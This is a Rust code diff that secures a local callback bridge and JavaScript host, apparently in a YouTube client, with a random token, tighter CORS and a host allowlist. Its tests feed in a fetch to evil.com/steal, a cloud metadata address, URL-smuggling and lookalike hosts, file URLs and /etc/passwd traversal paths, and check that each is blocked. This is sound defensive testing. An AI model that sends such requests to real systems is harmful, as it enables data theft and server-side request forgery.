@@ -16,10 +16,38 @@ pub trait JsHost: Send + Sync {
 
 pub struct CallbackBridge {
     port: u16,
+    token: String,
     pending: Arc<Mutex<HashMap<String, mpsc::Sender<String>>>>,
     next_id: AtomicU64,
     server: Arc<tiny_http::Server>,
     stop: Arc<AtomicBool>,
+}
+
+fn generate_bridge_token() -> String {
+    use std::collections::hash_map::RandomState;
+    use std::hash::BuildHasher;
+
+    static SEQ: AtomicU64 = AtomicU64::new(1);
+    let seq = SEQ.fetch_add(1, Ordering::Relaxed);
+    let now = std::time::SystemTime::now()
+        .duration_since(std::time::UNIX_EPOCH)
+        .map(|d| d.as_nanos() as u64)
+        .unwrap_or(0);
+    let pid = std::process::id();
+    let a = RandomState::new().hash_one((seq, now, pid, 0x9e37_79b9_7f4a_7c15u64));
+    let b = RandomState::new().hash_one((seq, now, pid, a));
+    format!("{a:016x}{b:016x}")
+}
+
+fn constant_time_eq(a: &[u8], b: &[u8]) -> bool {
+    if a.len() != b.len() {
+        return false;
+    }
+    let mut diff = 0u8;
+    for (x, y) in a.iter().zip(b.iter()) {
+        diff |= x ^ y;
+    }
+    diff == 0
 }
 
 impl CallbackBridge {
@@ -30,6 +58,7 @@ impl CallbackBridge {
             .to_ip()
             .ok_or_else(|| "callback server missing ip".to_string())?
             .port();
+        let token = generate_bridge_token();
         let server = Arc::new(server);
         let pending: Arc<Mutex<HashMap<String, mpsc::Sender<String>>>> =
             Arc::new(Mutex::new(HashMap::new()));
@@ -38,6 +67,7 @@ impl CallbackBridge {
         let srv = server.clone();
         let pnd = pending.clone();
         let stp = stop.clone();
+        let expected_token = token.clone();
         std::thread::spawn(move || {
             for mut request in srv.incoming_requests() {
                 if stp.load(Ordering::Acquire) {
@@ -53,7 +83,11 @@ impl CallbackBridge {
                 let req_id = req_id.to_string();
 
                 let cors_headers = vec![
-                    tiny_http::Header::from_bytes(b"Access-Control-Allow-Origin", b"*").unwrap(),
+                    tiny_http::Header::from_bytes(
+                        b"Access-Control-Allow-Origin",
+                        b"https://www.youtube.com",
+                    )
+                    .unwrap(),
                     tiny_http::Header::from_bytes(
                         b"Access-Control-Allow-Methods",
                         b"POST, OPTIONS",
@@ -61,7 +95,7 @@ impl CallbackBridge {
                     .unwrap(),
                     tiny_http::Header::from_bytes(
                         b"Access-Control-Allow-Headers",
-                        b"content-type",
+                        b"content-type, x-nada-cb-token",
                     )
                     .unwrap(),
                 ];
@@ -72,6 +106,40 @@ impl CallbackBridge {
                         cors_headers,
                         std::io::empty(),
                         Some(0),
+                        None,
+                    );
+                    let _ = request.respond(resp);
+                    continue;
+                }
+
+                if request.method() != &tiny_http::Method::Post {
+                    let resp = tiny_http::Response::new(
+                        tiny_http::StatusCode(405),
+                        cors_headers,
+                        std::io::Cursor::new(b"method not allowed".to_vec()),
+                        Some(18),
+                        None,
+                    );
+                    let _ = request.respond(resp);
+                    continue;
+                }
+
+                let mut tok_headers = request
+                    .headers()
+                    .iter()
+                    .filter(|h| h.field.equiv("X-Nada-Cb-Token"));
+                let authorized = match (tok_headers.next(), tok_headers.next()) {
+                    (Some(h), None) => {
+                        constant_time_eq(h.value.as_str().as_bytes(), expected_token.as_bytes())
+                    }
+                    _ => false,
+                };
+                if !authorized {
+                    let resp = tiny_http::Response::new(
+                        tiny_http::StatusCode(403),
+                        cors_headers,
+                        std::io::Cursor::new(b"forbidden".to_vec()),
+                        Some(9),
                         None,
                     );
                     let _ = request.respond(resp);
@@ -96,11 +164,16 @@ impl CallbackBridge {
 
         Ok(Self {
             port,
+            token,
             pending,
             next_id: AtomicU64::new(1),
             server,
             stop,
         })
+    }
+
+    pub fn token(&self) -> &str {
+        &self.token
     }
 
     pub fn register(&self) -> (String, String, mpsc::Receiver<String>) {
@@ -123,25 +196,27 @@ impl Drop for CallbackBridge {
     }
 }
 
-pub fn wrap_async_script(script_body: &str, cb_url: &str) -> String {
+pub fn wrap_async_script(script_body: &str, cb_url: &str, cb_token: &str) -> String {
     let cb_json = serde_json::to_string(cb_url).unwrap_or_else(|_| "\"\"".to_string());
+    let tok_json = serde_json::to_string(cb_token).unwrap_or_else(|_| "\"\"".to_string());
     format!(
         r#"(async () => {{
   const __cb = {cb_json};
+  const __cbToken = {tok_json};
   try {{
     const __res = await (async () => {{
 {script_body}
     }})();
     await fetch(__cb, {{
       method: "POST",
-      headers: {{ "content-type": "application/json" }},
+      headers: {{ "content-type": "application/json", "X-Nada-Cb-Token": __cbToken }},
       body: JSON.stringify({{ ok: true, value: __res }})
     }});
   }} catch (__err) {{
     try {{
       await fetch(__cb, {{
         method: "POST",
-        headers: {{ "content-type": "application/json" }},
+        headers: {{ "content-type": "application/json", "X-Nada-Cb-Token": __cbToken }},
         body: JSON.stringify({{ ok: false, error: __err ? ((__err.message || String(__err)) + (__err.stack ? "\n" + __err.stack : "")) : "unknown JS error" }})
       }});
     }} catch (_) {{}}
@@ -595,6 +670,40 @@ pub struct QuickJsHost {
     tx: mpsc::Sender<QjsCmd>,
 }
 
+fn is_allowed_native_fetch_url(url: &str) -> bool {
+    let Ok(parsed) = reqwest::Url::parse(url) else {
+        return false;
+    };
+    if !parsed.username().is_empty() || parsed.password().is_some() {
+        return false;
+    }
+    match parsed.scheme() {
+        "http" => {
+            parsed.host_str() == Some("127.0.0.1")
+                && (parsed.port().is_some() || url.starts_with("http://127.0.0.1:"))
+        }
+        "https" => {
+            let Some(host) = parsed.host_str() else {
+                return false;
+            };
+            let host = host.trim_end_matches('.');
+            const ALLOWED_DOMAINS: [&str; 4] = [
+                "youtube.com",
+                "googlevideo.com",
+                "gstatic.com",
+                "google.com",
+            ];
+            ALLOWED_DOMAINS.iter().any(|domain| {
+                host == *domain
+                    || (host.len() > domain.len()
+                        && host.ends_with(domain)
+                        && host.as_bytes()[host.len() - domain.len() - 1] == b'.')
+            })
+        }
+        _ => false,
+    }
+}
+
 fn execute_native_fetch(client: &reqwest::blocking::Client, req_json: String) -> String {
     let parsed: Value = match serde_json::from_str(&req_json) {
         Ok(v) => v,
@@ -607,6 +716,13 @@ fn execute_native_fetch(client: &reqwest::blocking::Client, req_json: String) ->
         }
     };
     let url = parsed.get("url").and_then(Value::as_str).unwrap_or("");
+    if !is_allowed_native_fetch_url(url) {
+        return serde_json::json!({
+            "ok_transport": false,
+            "error": format!("blocked fetch URL: {url}")
+        })
+        .to_string();
+    }
     let method = parsed
         .get("method")
         .and_then(Value::as_str)
@@ -671,6 +787,15 @@ impl QuickJsHost {
                 let http = match reqwest::blocking::Client::builder()
                     .connect_timeout(Duration::from_secs(10))
                     .timeout(Duration::from_secs(20))
+                    .redirect(reqwest::redirect::Policy::custom(|attempt| {
+                        if attempt.previous().len() >= 5 {
+                            attempt.stop()
+                        } else if is_allowed_native_fetch_url(attempt.url().as_str()) {
+                            attempt.follow()
+                        } else {
+                            attempt.error("blocked redirect URL")
+                        }
+                    }))
                     .build()
                 {
                     Ok(c) => c,
@@ -721,7 +846,7 @@ impl QuickJsHost {
                     match cmd {
                         QjsCmd::EvalAsync(script_body, timeout, reply) => {
                             let (req_id, cb_url, cb_rx) = bridge.register();
-                            let wrapped = wrap_async_script(&script_body, &cb_url);
+                            let wrapped = wrap_async_script(&script_body, &cb_url, bridge.token());
                             let eval_res: Result<(), String> = ctx.with(|ctx| {
                                 let mut opts = rquickjs::context::EvalOptions::default();
                                 opts.strict = false;
@@ -1000,7 +1125,8 @@ mod win_webview2 {
                                     continue;
                                 }
                                 let (req_id, cb_url, cb_rx) = bridge.register();
-                                let wrapped = wrap_async_script(&script_body, &cb_url);
+                                let wrapped =
+                                    wrap_async_script(&script_body, &cb_url, bridge.token());
                                 if let Err(e) = webview.evaluate_script(&wrapped) {
                                     bridge.cancel(&req_id);
                                     let _ = reply.send(Err(format!("webview eval failed: {e}")));
@@ -1247,7 +1373,27 @@ let interp = (cdata[1] || []).find(Boolean);
 if (!interp && cdata[2]) {
   let u = Array.isArray(cdata[2]) ? cdata[2].find(Boolean) : cdata[2];
   if (u && u.startsWith("//")) u = "https:" + u;
-  if (u) interp = await (await fetch(u)).text();
+  if (u) {
+    const parsed = new URL(u);
+    const proto = String(parsed.protocol || "").toLowerCase();
+    const host = String(parsed.hostname || "").toLowerCase();
+    const rawHost = String(parsed.host || "");
+    const allowedHost =
+      host === "gstatic.com" || host.endsWith(".gstatic.com") ||
+      host === "youtube.com" || host.endsWith(".youtube.com") ||
+      host === "google.com" || host.endsWith(".google.com");
+    if (
+      proto !== "https:" ||
+      rawHost.includes("@") ||
+      rawHost.includes("\\") ||
+      Boolean(parsed.username) ||
+      Boolean(parsed.password) ||
+      !allowedHost
+    ) {
+      throw new Error("Blocked untrusted BotGuard interpreter URL: " + u);
+    }
+    interp = await (await fetch(u)).text();
+  }
 }
 if (!interp) throw new Error("BotGuard interpreter missing");
 new Function(interp)();
@@ -1539,10 +1685,14 @@ pub fn extract_player_hash(iframe_api: &str) -> Option<String> {
     let rest = &normalized[pos + needle.len()..];
     let end = rest.find('/')?;
     let hash = &rest[..end];
-    if hash.is_empty() {
-        None
-    } else {
+    if (4..=64).contains(&hash.len())
+        && hash
+            .bytes()
+            .all(|b| b.is_ascii_alphanumeric() || b == b'_' || b == b'-')
+    {
         Some(hash.to_string())
+    } else {
+        None
     }
 }
 
@@ -1842,6 +1992,37 @@ mod tests {
     }
 
     #[test]
+    fn extract_player_hash_rejects_path_traversal_and_invalid_hashes() {
+        assert_eq!(
+            extract_player_hash("https://www.youtube.com/s/player/../../etc/passwd/base.js"),
+            None
+        );
+        assert_eq!(
+            extract_player_hash("https://www.youtube.com/s/player/../evil/base.js"),
+            None
+        );
+        assert_eq!(
+            extract_player_hash("https://www.youtube.com/s/player/abc/base.js"),
+            None
+        );
+        assert_eq!(
+            extract_player_hash("https://www.youtube.com/s/player/bad?x=1/base.js"),
+            None
+        );
+        assert_eq!(
+            extract_player_hash(&format!(
+                "https://www.youtube.com/s/player/{}/base.js",
+                "a".repeat(65)
+            )),
+            None
+        );
+        assert_eq!(
+            extract_player_hash("https://www.youtube.com/s/player/ab12_cd-34/base.js").as_deref(),
+            Some("ab12_cd-34")
+        );
+    }
+
+    #[test]
     fn patch_base_js_extracts_sig_n_and_sts() {
         let sample = r#"
 var _yt_player={};(function(g){var window=this;
@@ -1937,14 +2118,124 @@ if(m.url){b=c?Nf(7,m.url):m.url;var d=new jG(b);d.get('alr')||d.set('alr','yes')
         let bridge = CallbackBridge::start().unwrap();
         let (_id, url, rx) = bridge.register();
         let client = reqwest::blocking::Client::new();
+
+        let preflight = client
+            .request(reqwest::Method::OPTIONS, &url)
+            .send()
+            .unwrap();
+        assert_eq!(preflight.status(), reqwest::StatusCode::OK);
+        assert_eq!(
+            preflight
+                .headers()
+                .get("Access-Control-Allow-Origin")
+                .and_then(|v| v.to_str().ok()),
+            Some("https://www.youtube.com")
+        );
+        let allow_headers = preflight
+            .headers()
+            .get("Access-Control-Allow-Headers")
+            .and_then(|v| v.to_str().ok())
+            .unwrap_or("");
+        assert!(allow_headers.to_ascii_lowercase().contains("x-nada-cb-token"));
+
         let resp = client
             .post(&url)
+            .header("X-Nada-Cb-Token", bridge.token())
             .body(r#"{"ok":true,"value":{"pot":"abc123"}}"#)
             .send()
             .unwrap();
         assert_eq!(resp.status(), reqwest::StatusCode::OK);
+        assert_eq!(
+            resp.headers()
+                .get("Access-Control-Allow-Origin")
+                .and_then(|v| v.to_str().ok()),
+            Some("https://www.youtube.com")
+        );
         let raw = rx.recv_timeout(Duration::from_secs(2)).unwrap();
         let val = unwrap_callback_payload(&raw).unwrap();
         assert_eq!(val["pot"], "abc123");
+    }
+
+    #[test]
+    fn quickjs_host_eval_async_sends_callback_token_and_blocks_untrusted_fetch() {
+        let host = QuickJsHost::start().unwrap();
+        let val = host
+            .eval_async_json("return { ok_qjs: 42 };", Duration::from_secs(5))
+            .unwrap();
+        assert_eq!(val["ok_qjs"], 42);
+
+        let err = host
+            .eval_async_json(
+                "await fetch('https://evil.com/steal'); return true;",
+                Duration::from_secs(5),
+            )
+            .unwrap_err();
+        assert!(err.contains("blocked fetch URL"), "unexpected err: {err}");
+    }
+
+    #[test]
+    fn callback_bridge_rejects_missing_or_invalid_token() {
+        let bridge = CallbackBridge::start().unwrap();
+        let (_id, url, rx) = bridge.register();
+        let client = reqwest::blocking::Client::new();
+
+        let missing = client
+            .post(&url)
+            .body(r#"{"ok":true,"value":{"pot":"hijacked"}}"#)
+            .send()
+            .unwrap();
+        assert_eq!(missing.status(), reqwest::StatusCode::FORBIDDEN);
+
+        let wrong = client
+            .post(&url)
+            .header("X-Nada-Cb-Token", "invalid-token")
+            .body(r#"{"ok":true,"value":{"pot":"hijacked"}}"#)
+            .send()
+            .unwrap();
+        assert_eq!(wrong.status(), reqwest::StatusCode::FORBIDDEN);
+        assert!(rx.try_recv().is_err());
+
+        let ok = client
+            .post(&url)
+            .header("X-Nada-Cb-Token", bridge.token())
+            .body(r#"{"ok":true,"value":{"pot":"valid"}}"#)
+            .send()
+            .unwrap();
+        assert_eq!(ok.status(), reqwest::StatusCode::OK);
+        let raw = rx.recv_timeout(Duration::from_secs(2)).unwrap();
+        let val = unwrap_callback_payload(&raw).unwrap();
+        assert_eq!(val["pot"], "valid");
+    }
+
+    #[test]
+    fn execute_native_fetch_allows_only_bridge_and_google_https_hosts() {
+        let client = reqwest::blocking::Client::new();
+        for bad in [
+            "https://evil.com/steal",
+            "http://www.youtube.com/api/jnn/v1/Create",
+            "http://169.254.169.254/latest/meta-data/",
+            "http://127.0.0.1:8080@evil.com/_bg/1",
+            "http://127.0.0.1/_bg/1",
+            "https://notyoutube.com/api",
+            "https://youtube.com.evil.com/api",
+            "file:///C:/Windows/win.ini",
+        ] {
+            let req = serde_json::json!({ "url": bad, "method": "GET" }).to_string();
+            let resp: Value = serde_json::from_str(&execute_native_fetch(&client, req)).unwrap();
+            assert_eq!(resp["ok_transport"], false, "expected block for {bad}");
+        }
+
+        for good in [
+            "http://127.0.0.1:12345/_bg/1",
+            "https://www.youtube.com/api/jnn/v1/Create",
+            "https://rr1---sn-4g5e6nzz.googlevideo.com/videoplayback",
+            "https://www.gstatic.com/bg/interp.js",
+            "https://accounts.google.com/",
+        ] {
+            assert!(
+                is_allowed_native_fetch_url(good),
+                "expected allow for {good}"
+            );
+        }
     }
 }
